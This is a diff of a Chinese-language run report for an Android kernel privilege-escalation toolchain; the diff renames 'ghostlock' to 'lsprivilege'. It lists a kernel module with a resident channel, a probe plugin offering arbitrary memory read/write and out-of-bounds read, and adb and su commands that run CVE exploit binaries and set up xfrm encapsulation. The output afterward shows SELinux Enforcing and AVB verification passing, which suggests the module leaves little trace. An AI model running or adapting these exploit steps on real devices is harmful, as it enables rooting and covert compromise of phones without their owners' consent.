@@ -8,19 +8,19 @@
 | 制品 | 说明 |
 |---|---|
 | native `7751550`（δ-4） | `plugin/host_ops.*` 导出 + 窗口内 `POST_TERMINAL` 同步派发 + fail-soft |
-| `ghostlock-android13-5.15.ko` 23512 B | δ-3 常驻通道 + `chmod/chcon` 脚本 |
+| `lsprivilege-android13-5.15.ko` 23512 B | δ-3 常驻通道 + `chmod/chcon` 脚本 |
 | `tools/plugins/glk_probe.so` 6824 B，sha256 `180f24a5…` | 真插件：`read_u64` / `read_bytes` / 幂等 `write_bytes` / 越界读 |
 
 ## 命令
 
 ```sh
 # 冷启后 su 尚不存在，先用 43499 取证（提权本身不需要 root），再用 su 建试验台
-adb shell 'cd /data/local/tmp && GHOSTLOCK_HOME=/data/local/tmp ./glk-43499 \
+adb shell 'cd /data/local/tmp && LSPRIVILEGE_HOME=/data/local/tmp ./glk-43499 \
   --load-prebuilt-profile /data/local/tmp/profile-43499.bin'
 su -c "ip xfrm state add … spi 0x4a1f0011 … encap espinudp 4500 4500 0.0.0.0"
 su -c 'setsid /data/local/tmp/espencap 4500 </dev/null >/dev/null 2>&1 &'
 # 端到端（dev/gate-only：--plugin 仅与 --run-cve-2026-43284 同用）
-adb shell 'cd /data/local/tmp && GHOSTLOCK_HOME=/data/local/tmp ./glk-d4 \
+adb shell 'cd /data/local/tmp && LSPRIVILEGE_HOME=/data/local/tmp ./glk-d4 \
   --run-cve-2026-43284 /data/local/tmp/helper.ko /vendor/lib64/libbinderdebug.so \
   --stage=full --plugin /data/local/tmp/glk_probe.so < /data/local/tmp/frame.bin'
 ```
@@ -39,7 +39,7 @@ GLK_STATUS run.wait outcome=LkmLoaded terminus=1 error=None
 GLK_STATUS run.cve_2026_43284 ok error=None
 ```
 
-**事后**：`ghostlock=0`、`/dev/glk` 不存在、`Enforcing`；dmesg `resident window closed (calls=5 reason=explicit)`；
+**事后**：`lsprivilege=0`、`/dev/glk` 不存在、`Enforcing`；dmesg `resident window closed (calls=5 reason=explicit)`；
 AVB `ok=12 fail=0 sig_ok=5` → **`AVB_VERIFY=OK`**。
 
 ## 判读
